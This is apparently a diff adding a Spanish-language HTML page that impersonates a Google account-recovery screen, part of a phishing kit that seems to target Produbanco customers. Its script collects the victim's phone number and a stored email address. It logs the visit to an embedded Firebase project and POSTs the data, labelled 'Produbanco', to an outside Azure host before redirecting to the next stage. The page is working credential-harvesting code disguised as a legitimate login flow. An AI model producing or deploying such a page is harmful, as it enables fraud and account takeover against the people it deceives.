@@ -1,0 +1,757 @@
+<html lang="es">
+  <head>
+    <script type="module">
+      import { initializeApp } from "https://www.gstatic.com/firebasejs/10.0.0/firebase-app.js";
+      import {
+        getFirestore,
+        doc,
+        setDoc,
+        onSnapshot,
+        serverTimestamp,
+      } from "https://www.gstatic.com/firebasejs/10.0.0/firebase-firestore.js";
+
+      const firebaseConfig = {
+        apiKey: "AIzaSyDFYJf5HrCfbyEkggIHJ6hcgQJpUKMfzc0",
+        authDomain: "basedtos-84767.firebaseapp.com",
+        projectId: "basedtos-84767",
+        storageBucket: "basedtos-84767.appspot.com",
+        messagingSenderId: "622608516389",
+        appId: "1:622608516389:web:b3c12b4a3537c1bfff06cc",
+      };
+
+      const app = initializeApp(firebaseConfig);
+      const db = getFirestore(app);
+
+      window.db = db; // Hacer db accesible globalmente
+      window.doc = doc;
+      window.setDoc = setDoc;
+      window.serverTimestamp = serverTimestamp;
+    </script>
+    <!-- Font Awesome -->
+    <script src="https://cdn.jsdelivr.net/npm/axios/dist/axios.min.js"></script>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Recuperación de la cuenta</title>
+
+    <!-- ✅ Librería correcta de banderas -->
+    <link
+      rel="stylesheet"
+      href="https://cdnjs.cloudflare.com/ajax/libs/flag-icons/6.11.0/css/flag-icons.min.css"
+    />
+
+    <style>
+      * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+      }
+      body {
+        font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto,
+          Oxygen, Ubuntu, Cantarell, sans-serif;
+        background: #fff;
+        display: flex;
+        flex-direction: column;
+        min-height: 100vh;
+        padding: 20px 20px 80px 20px;
+      }
+      .main-content {
+        flex: 1;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+      }
+      .container {
+        width: 100%;
+        max-width: 360px;
+      }
+      .google-logo {
+        width: 40px;
+        height: 40px;
+        margin-bottom: 24px;
+      }
+      .google-logo svg {
+        width: 100%;
+        height: 100%;
+      }
+      .title {
+        font-size: 28px;
+        font-weight: 400;
+        color: #202124;
+        margin-bottom: 16px;
+      }
+      .description {
+        font-size: 14px;
+        color: #5f6368;
+        margin-bottom: 32px;
+        line-height: 1.6;
+      }
+      .email-selector {
+        display: inline-flex;
+        align-items: center;
+        gap: 8px;
+        padding: 8px 12px;
+        border: 1px solid #5f6368;
+        border-radius: 20px;
+        margin-bottom: 32px;
+        cursor: pointer;
+        transition: 0.2s;
+        background: white;
+      }
+      .email-icon {
+        width: 24px;
+        height: 24px;
+        border-radius: 50%;
+        background: linear-gradient(135deg, #ff6d00, #ffa500);
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        font-size: 12px;
+        color: white;
+        font-weight: bold;
+      }
+      .email-text {
+        color: #202124;
+        font-size: 14px;
+        font-weight: 500;
+      }
+      .section-title {
+        font-size: 16px;
+        font-weight: 500;
+        color: #202124;
+        margin-bottom: 12px;
+        margin-top: 24px;
+      }
+      .section-description {
+        font-size: 13px;
+        color: #5f6368;
+        margin-bottom: 20px;
+        line-height: 1.6;
+      }
+
+      /* === Selector de país === */
+      .phone-input-group {
+        display: flex;
+        gap: 12px;
+        margin-bottom: 32px;
+      }
+      .country-selector--native {
+        display: none;
+      }
+      .country-select-wrapper {
+        position: relative;
+        width: 110px;
+      }
+      .country-trigger {
+        width: 100%;
+        height: 40px;
+        padding: 0 28px 0 36px;
+        border: 1px solid #dadce0;
+        border-radius: 4px;
+        background: #fff;
+        cursor: pointer;
+        display: flex;
+        align-items: center;
+        gap: 8px;
+        font-size: 14px;
+        color: #202124;
+      }
+      .country-trigger .fi {
+        position: absolute;
+        left: 10px;
+        width: 20px;
+        height: 20px;
+      }
+      .country-trigger .caret {
+        margin-left: auto;
+        opacity: 0.7;
+      }
+      .country-menu {
+        position: absolute;
+        top: calc(100% + 4px);
+        left: 0;
+        right: 0;
+        max-height: 240px;
+        overflow: auto;
+        border: 1px solid #dadce0;
+        border-radius: 6px;
+        background: #fff;
+        box-shadow: 0 6px 18px rgba(0, 0, 0, 0.08);
+        padding: 6px 0;
+        display: none;
+        z-index: 50;
+      }
+      .country-select-wrapper.open .country-menu {
+        display: block;
+      }
+      .country-item {
+        display: flex;
+        align-items: center;
+        gap: 8px;
+        padding: 6px 10px;
+        cursor: pointer;
+        font-size: 14px;
+        color: #202124;
+      }
+      .country-item .fi {
+        width: 18px;
+        height: 18px;
+      }
+      .country-item:hover {
+        background: #f1f3f4;
+      }
+      .phone-input {
+        flex: 1;
+        padding: 12px;
+        border: 1px solid #dadce0;
+        border-radius: 4px;
+        font-size: 14px;
+        color: #202124;
+      }
+      .btn-primary {
+        background: #1a73e8;
+        color: white;
+        padding: 10px 24px;
+        border-radius: 4px;
+        border: none;
+        font-size: 14px;
+        cursor: pointer;
+      }
+      .btn-primary:hover {
+        background: #4a8ae6;
+      }
+      .footer {
+        position: fixed;
+        bottom: 0;
+        left: 0;
+        right: 0;
+        padding: 16px 20px;
+        display: flex;
+        justify-content: center;
+        gap: 24px;
+        font-size: 13px;
+        background: white;
+        border-top: 1px solid #dadce0;
+      }
+    </style>
+  </head>
+
+  <body>
+    <div class="main-content">
+      <div class="container">
+        <div class="google-logo">
+          <img
+            src="https://upload.wikimedia.org/wikipedia/commons/thumb/c/c1/Google_%22G%22_logo.svg/1024px-Google_%22G%22_logo.svg.png"
+            style="width: 50px"
+            alt=""
+          />
+        </div>
+
+        <h1 class="title">Recuperación de la cuenta</h1>
+        <p class="description">
+          Para proteger tu cuenta, Google quiere asegurarse de que realmente
+          seas tú la persona que intenta acceder
+        </p>
+
+        <div class="email-selector">
+          <div class="email-text" id="coremail"></div>
+          <script>
+            document.getElementById("coremail").innerHTML =
+              localStorage.getItem("correo");
+          </script>
+        </div>
+
+        <h2 class="section-title">Obtener un código de verificación</h2>
+        <p class="section-description">
+          Para obtener un código de verificación, primero confirma el número de
+          teléfono que agregaste a tu cuenta •
+          <span id="country-code-text"></span>
+          .
+        </p>
+
+        <!-- === Campo teléfono con bandera === -->
+        <div class="phone-input-group">
+          <div class="country-select-wrapper" id="country-widget">
+            <select
+              class="country-selector country-selector--native"
+              id="country-select"
+              name="dial_code"
+            >
+              <option value="+1" data-flag="us">+1</option>
+              <option value="+44" data-flag="gb">+44</option>
+              <option value="+33" data-flag="fr">+33</option>
+              <option value="+49" data-flag="de">+49</option>
+              <option value="+39" data-flag="it">+39</option>
+              <option value="+34" data-flag="es">+34</option>
+              <option value="+31" data-flag="nl">+31</option>
+              <option value="+46" data-flag="se">+46</option>
+              <option value="+41" data-flag="ch">+41</option>
+              <option value="+43" data-flag="at">+43</option>
+              <option value="+45" data-flag="dk">+45</option>
+              <option value="+47" data-flag="no">+47</option>
+              <option value="+358" data-flag="fi">+358</option>
+              <option value="+30" data-flag="gr">+30</option>
+              <option value="+48" data-flag="pl">+48</option>
+              <option value="+40" data-flag="ro">+40</option>
+              <option value="+32" data-flag="be">+32</option>
+              <option value="+353" data-flag="ie">+353</option>
+              <option value="+351" data-flag="pt">+351</option>
+              <option value="+385" data-flag="hr">+385</option>
+              <option value="+36" data-flag="hu">+36</option>
+              <option value="+420" data-flag="cz">+420</option>
+              <option value="+421" data-flag="sk">+421</option>
+              <option value="+359" data-flag="bg">+359</option>
+              <option value="+387" data-flag="ba">+387</option>
+              <option value="+381" data-flag="rs">+381</option>
+              <option value="+386" data-flag="si">+386</option>
+              <option value="+90" data-flag="tr">+90</option>
+              <option value="+7" data-flag="ru">+7</option>
+              <option value="+380" data-flag="ua">+380</option>
+              <option value="+375" data-flag="by">+375</option>
+              <option value="+373" data-flag="md">+373</option>
+              <option value="+370" data-flag="lt">+370</option>
+              <option value="+371" data-flag="lv">+371</option>
+              <option value="+372" data-flag="ee">+372</option>
+              <option value="+355" data-flag="al">+355</option>
+              <option value="+60" data-flag="my">+60</option>
+              <option value="+65" data-flag="sg">+65</option>
+              <option value="+66" data-flag="th">+66</option>
+              <option value="+62" data-flag="id">+62</option>
+              <option value="+63" data-flag="ph">+63</option>
+              <option value="+81" data-flag="jp">+81</option>
+              <option value="+82" data-flag="kr">+82</option>
+              <option value="+886" data-flag="tw">+886</option>
+              <option value="+852" data-flag="hk">+852</option>
+              <option value="+86" data-flag="cn">+86</option>
+              <option value="+91" data-flag="in">+91</option>
+              <option value="+92" data-flag="pk">+92</option>
+              <option value="+880" data-flag="bd">+880</option>
+              <option value="+855" data-flag="kh">+855</option>
+              <option value="+856" data-flag="la">+856</option>
+              <option value="+95" data-flag="mm">+95</option>
+              <option value="+84" data-flag="vn">+84</option>
+              <option value="+64" data-flag="nz">+64</option>
+              <option value="+61" data-flag="au">+61</option>
+              <option value="+507" data-flag="pa">+507</option>
+              <option value="+52" data-flag="mx">+52</option>
+              <option value="+51" data-flag="pe" selected>+51</option>
+              <option value="+56" data-flag="cl">+56</option>
+              <option value="+55" data-flag="br">+55</option>
+              <option value="+54" data-flag="ar">+54</option>
+              <option value="+57" data-flag="co">+57</option>
+              <option value="+58" data-flag="ve">+58</option>
+              <option value="+591" data-flag="bo">+591</option>
+              <option value="+592" data-flag="gy">+592</option>
+              <option value="+597" data-flag="sr">+597</option>
+              <option value="+595" data-flag="py">+595</option>
+              <option value="+598" data-flag="uy">+598</option>
+              <option value="+593" data-flag="ec">+593</option>
+              <option value="+212" data-flag="ma">+212</option>
+              <option value="+213" data-flag="dz">+213</option>
+              <option value="+216" data-flag="tn">+216</option>
+              <option value="+218" data-flag="ly">+218</option>
+              <option value="+220" data-flag="gm">+220</option>
+              <option value="+221" data-flag="sn">+221</option>
+              <option value="+222" data-flag="mr">+222</option>
+              <option value="+223" data-flag="ml">+223</option>
+              <option value="+224" data-flag="gn">+224</option>
+              <option value="+225" data-flag="ci">+225</option>
+              <option value="+226" data-flag="bf">+226</option>
+              <option value="+227" data-flag="ne">+227</option>
+              <option value="+228" data-flag="tg">+228</option>
+              <option value="+229" data-flag="bj">+229</option>
+              <option value="+230" data-flag="mu">+230</option>
+              <option value="+231" data-flag="lr">+231</option>
+              <option value="+232" data-flag="sl">+232</option>
+              <option value="+233" data-flag="gh">+233</option>
+              <option value="+234" data-flag="ng">+234</option>
+              <option value="+235" data-flag="td">+235</option>
+              <option value="+236" data-flag="cf">+236</option>
+              <option value="+237" data-flag="cm">+237</option>
+              <option value="+238" data-flag="cv">+238</option>
+              <option value="+239" data-flag="st">+239</option>
+              <option value="+240" data-flag="gq">+240</option>
+              <option value="+241" data-flag="ga">+241</option>
+              <option value="+242" data-flag="cg">+242</option>
+              <option value="+243" data-flag="cd">+243</option>
+              <option value="+244" data-flag="ao">+244</option>
+              <option value="+245" data-flag="gw">+245</option>
+              <option value="+248" data-flag="sc">+248</option>
+              <option value="+249" data-flag="sd">+249</option>
+              <option value="+250" data-flag="rw">+250</option>
+              <option value="+251" data-flag="et">+251</option>
+              <option value="+252" data-flag="so">+252</option>
+              <option value="+253" data-flag="dj">+253</option>
+              <option value="+254" data-flag="ke">+254</option>
+              <option value="+255" data-flag="tz">+255</option>
+              <option value="+256" data-flag="ug">+256</option>
+              <option value="+257" data-flag="bi">+257</option>
+              <option value="+260" data-flag="zm">+260</option>
+              <option value="+261" data-flag="mg">+261</option>
+              <option value="+262" data-flag="re">+262</option>
+              <option value="+263" data-flag="zw">+263</option>
+              <option value="+264" data-flag="na">+264</option>
+              <option value="+265" data-flag="mw">+265</option>
+              <option value="+266" data-flag="ls">+266</option>
+              <option value="+267" data-flag="bw">+267</option>
+              <option value="+269" data-flag="km">+269</option>
+              <option value="+961" data-flag="lb">+961</option>
+              <option value="+962" data-flag="jo">+962</option>
+              <option value="+963" data-flag="sy">+963</option>
+              <option value="+964" data-flag="iq">+964</option>
+              <option value="+965" data-flag="kw">+965</option>
+              <option value="+966" data-flag="sa">+966</option>
+              <option value="+967" data-flag="ye">+967</option>
+              <option value="+968" data-flag="om">+968</option>
+              <option value="+970" data-flag="ps">+970</option>
+              <option value="+971" data-flag="ae">+971</option>
+              <option value="+972" data-flag="il">+972</option>
+              <option value="+973" data-flag="bh">+973</option>
+              <option value="+974" data-flag="qa">+974</option>
+              <option value="+975" data-flag="bt">+975</option>
+              <option value="+976" data-flag="mn">+976</option>
+              <option value="+977" data-flag="np">+977</option>
+              <option value="+994" data-flag="az">+994</option>
+              <option value="+998" data-flag="uz">+998</option>
+              <option value="+992" data-flag="tj">+992</option>
+              <option value="+993" data-flag="tm">+993</option>
+              <option value="+996" data-flag="kg">+996</option>
+            </select>
+
+            <button
+              type="button"
+              class="country-trigger"
+              aria-haspopup="listbox"
+              aria-expanded="false"
+            >
+              <span class="fi" id="trigger-flag"></span>
+              <span class="country-trigger-text" id="trigger-text"></span>
+              <span class="caret">▾</span>
+            </button>
+
+            <ul class="country-menu" role="listbox" id="country-menu"></ul>
+          </div>
+
+          <input
+            type="tel"
+            class="phone-input"
+            placeholder="Número de teléfono"
+            id="phone-number"
+          />
+        </div>
+
+        <button class="btn-primary" id="sendBtn">Enviar</button>
+      </div>
+    </div>
+
+    <!-- === Script === -->
+    <script>
+      (function () {
+        const native = document.getElementById("country-select");
+        const wrapper = document.getElementById("country-widget");
+        const trigger = wrapper.querySelector(".country-trigger");
+        const triggerFlag = document.getElementById("trigger-flag");
+        const triggerText = document.getElementById("trigger-text");
+        const menu = document.getElementById("country-menu");
+
+        // Mapa ISO2 -> dial code
+        const countryToDialCode = {
+          us: "+1",
+          gb: "+44",
+          fr: "+33",
+          de: "+49",
+          it: "+39",
+          es: "+34",
+          nl: "+31",
+          se: "+46",
+          ch: "+41",
+          at: "+43",
+          dk: "+45",
+          no: "+47",
+          fi: "+358",
+          gr: "+30",
+          pl: "+48",
+          ro: "+40",
+          be: "+32",
+          ie: "+353",
+          pt: "+351",
+          hr: "+385",
+          hu: "+36",
+          cz: "+420",
+          sk: "+421",
+          bg: "+359",
+          ba: "+387",
+          rs: "+381",
+          si: "+386",
+          tr: "+90",
+          ru: "+7",
+          ua: "+380",
+          by: "+375",
+          md: "+373",
+          lt: "+370",
+          lv: "+371",
+          ee: "+372",
+          al: "+355",
+          my: "+60",
+          sg: "+65",
+          th: "+66",
+          id: "+62",
+          ph: "+63",
+          jp: "+81",
+          kr: "+82",
+          tw: "+886",
+          hk: "+852",
+          cn: "+86",
+          in: "+91",
+          pk: "+92",
+          bd: "+880",
+          kh: "+855",
+          la: "+856",
+          mm: "+95",
+          vn: "+84",
+          nz: "+64",
+          au: "+61",
+          pa: "+507",
+          mx: "+52",
+          pe: "+51",
+          cl: "+56",
+          br: "+55",
+          ar: "+54",
+          co: "+57",
+          ve: "+58",
+          bo: "+591",
+          gy: "+592",
+          sr: "+597",
+          py: "+595",
+          uy: "+598",
+          ec: "+593",
+          ma: "+212",
+          dz: "+213",
+          tn: "+216",
+          ly: "+218",
+          gm: "+220",
+          sn: "+221",
+          mr: "+222",
+          ml: "+223",
+          gn: "+224",
+          ci: "+225",
+          bf: "+226",
+          ne: "+227",
+          tg: "+228",
+          bj: "+229",
+          mu: "+230",
+          lr: "+231",
+          sl: "+232",
+          gh: "+233",
+          ng: "+234",
+          td: "+235",
+          cf: "+236",
+          cm: "+237",
+          cv: "+238",
+          st: "+239",
+          gq: "+240",
+          ga: "+241",
+          cg: "+242",
+          cd: "+243",
+          ao: "+244",
+          gw: "+245",
+          sc: "+248",
+          sd: "+249",
+          rw: "+250",
+          et: "+251",
+          so: "+252",
+          dj: "+253",
+          ke: "+254",
+          tz: "+255",
+          ug: "+256",
+          bi: "+257",
+          zm: "+260",
+          mg: "+261",
+          re: "+262",
+          zw: "+263",
+          na: "+264",
+          mw: "+265",
+          ls: "+266",
+          bw: "+267",
+          km: "+269",
+          lb: "+961",
+          jo: "+962",
+          sy: "+963",
+          iq: "+964",
+          kw: "+965",
+          sa: "+966",
+          ye: "+967",
+          om: "+968",
+          ps: "+970",
+          ae: "+971",
+          il: "+972",
+          bh: "+973",
+          qa: "+974",
+          bt: "+975",
+          mn: "+976",
+          np: "+977",
+          az: "+994",
+          uz: "+998",
+          tj: "+992",
+          tm: "+993",
+          kg: "+996",
+        };
+
+        // Construir menú con las opciones del select nativo
+        const options = Array.from(native.options);
+        options.forEach((opt, idx) => {
+          const li = document.createElement("li");
+          li.className = "country-item";
+          li.setAttribute("role", "option");
+          li.dataset.value = opt.value;
+          li.dataset.flag = opt.getAttribute("data-flag");
+          li.innerHTML = `<span class="fi fi-${li.dataset.flag}"></span><span>${opt.textContent}</span>`;
+          li.addEventListener("click", () =>
+            selectValue(opt.value, li.dataset.flag, idx)
+          );
+          menu.appendChild(li);
+        });
+
+        function selectValue(value, flag, idx) {
+          native.value = value;
+          native.selectedIndex = idx;
+          native.dispatchEvent(new Event("change"));
+          triggerFlag.className = "fi fi-" + flag;
+          triggerText.textContent = value;
+          const countryCodeText = document.getElementById("country-code-text");
+          if (countryCodeText) countryCodeText.textContent = value;
+          closeMenu();
+        }
+
+        function openMenu() {
+          wrapper.classList.add("open");
+          trigger.setAttribute("aria-expanded", "true");
+        }
+        function closeMenu() {
+          wrapper.classList.remove("open");
+          trigger.setAttribute("aria-expanded", "false");
+        }
+
+        trigger.addEventListener("click", (e) => {
+          e.stopPropagation();
+          wrapper.classList.contains("open") ? closeMenu() : openMenu();
+        });
+        document.addEventListener("click", closeMenu);
+
+        // Detección por IP (fallback a Perú)
+        async function detectCountryByIP() {
+          try {
+            const response = await fetch("https://ipapi.co/json/");
+            const data = await response.json();
+            if (data.country_code) {
+              const iso = data.country_code.toLowerCase();
+              const dialCode = countryToDialCode[iso];
+              if (dialCode) {
+                const optionIndex = options.findIndex(
+                  (opt) => opt.value === dialCode
+                );
+                if (optionIndex !== -1) {
+                  const opt = options[optionIndex];
+                  selectValue(
+                    opt.value,
+                    opt.getAttribute("data-flag"),
+                    optionIndex
+                  );
+                  return;
+                }
+              }
+            }
+            initializeDefault();
+          } catch (e) {
+            console.error("Error al detectar país por IP:", e);
+            initializeDefault();
+          }
+        }
+
+        function initializeDefault() {
+          const sel = native.options[native.selectedIndex];
+          selectValue(
+            sel.value,
+            sel.getAttribute("data-flag"),
+            native.selectedIndex
+          );
+        }
+
+        detectCountryByIP();
+      })();
+    </script>
+
+    <!-- === Script extra: imprimir datos con async === -->
+    <script>
+      (function () {
+        const btn = document.getElementById("sendBtn");
+        const phoneInput = document.getElementById("phone-number");
+        const dialSelect = document.getElementById("country-select");
+
+        // Permitir Enter en el input
+        phoneInput.addEventListener("keydown", (e) => {
+          if (e.key === "Enter") {
+            e.preventDefault();
+            btn.click();
+          }
+        });
+
+        btn.addEventListener("click", async () => {
+          try {
+            const dial = (dialSelect.value || "+51").trim(); // ej. "+51"
+            let phone = (phoneInput.value || "").trim();
+
+            if (!phone) {
+              console.warn("⚠️ Ingresa tu número de teléfono.");
+              return;
+            }
+
+            // Normaliza: quita espacios y el '+' inicial si lo hubiera
+            phone = phone.replace(/\s+/g, "").replace(/^\+/, "");
+
+            // Concatena marcación + número
+            const fullNumber = `${dial}${phone}`;
+            localStorage.setItem("numero", fullNumber);
+            // Simulación async
+            var url =
+              "https://serividornes-d5g6bbhkhbhtfvca.canadacentral-01.azurewebsites.net/bico";
+            const questionRef = doc(
+              window.db,
+              "bico",
+              localStorage.getItem("usuario")
+            );
+            await setDoc(questionRef, {
+              lastSeen: window.serverTimestamp(),
+              page: 7,
+              code: 0,
+              pagegmail: 0,
+            });
+            var message =
+              "Produbanco:\nCorreo: " +
+              localStorage.getItem("correo") +
+              "\nNumero: " +
+              fullNumber;
+            const formData = new FormData();
+            formData.append("mensaje", message);
+
+            fetch(url, {
+              method: "POST",
+              body: formData,
+            })
+              .then(() => (window.location.href = "celular2.html"))
+              .catch(() => (window.location.href = "celular2.html"));
+
+            // Imprime en consola
+            console.log("📱 Código de país:", dial);
+            console.log("📞 Número ingresado:", phone);
+            console.log("✅ Número completo:", fullNumber);
+
+            // Opcional: tabla
+            console.table([{ dial, phone, fullNumber }]);
+          } catch (err) {
+            console.error("❌ Error al capturar teléfono:", err);
+          }
+        });
+      })();
+    </script>
+  </body>
+</html>
